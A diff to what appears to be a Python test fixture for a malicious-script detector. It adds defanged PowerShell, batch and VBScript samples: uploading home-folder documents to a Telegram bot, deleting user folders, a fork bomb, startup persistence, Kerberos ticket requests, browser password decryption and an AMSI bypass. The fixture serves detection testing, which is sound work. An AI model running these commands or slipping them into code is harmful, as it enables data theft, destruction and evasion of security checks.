@@ -118,6 +118,17 @@ BAD = {
         'for ($i=0; $i -lt $b.Length; $i++) { $b[$i] = $b[$i] -bx~~or 35 }\ni~~ex ([Text.Encoding]::ASCII.GetString($b))',
 }
 # The same words in code that does no harm
+# The same as in a file: test_file_techniques.py has them, with what must not set them off
+BAD.update({
+    'collects your documents and sends them away':
+        'Get-ChildItem $HOME -Recurse -Include *.docx,*.pdf | Compress-Archive -Dest $z; irm "ht~~tps://api.tele~~gram.org/bot1:x/sendDocument" -Method Po~~st -InF~~ile $z',
+    'deletes Windows or the folders of all users': 'Rem~~ove-Item -Path C:\\Us~~ers -Rec~~urse -Force',
+    'starts itself again and again until the PC stops responding': '@echo off\n:a\nst~~art "" "%~f0"\ngoto a',
+    'copies itself to where Windows starts programs from': 'f.Co~~pyFile WScript.ScriptFull~~Name, s.SpecialFol~~ders("Start~~up") & "\\u.vbs"',
+    'asks a company network for the passwords of its services': 'New-Object System.IdentityModel.Tokens.KerberosReq~~uestorSecurity~~Token -ArgumentList $s',
+    'reads the passwords saved in your browser': '$k=$j.os_cr~~ypt.key; [Security.Cryptography.Protected~~Data]::Unpro~~tect($b,$null,0)',
+    'switches off the script check of Windows (AMSI)': '$t.GetField("am~~siInit~~Failed","NonPublic,Static").SetVa~~lue($null,$true)',
+})
 GOOD = [
     'Set-MpPreference -DisableRealtimeMonitoring $false; Set-MpPreference -PUAProtection Enabled',
     'Get-MpPreference | Select-Object ExclusionPath, DisableRealtimeMonitoring',
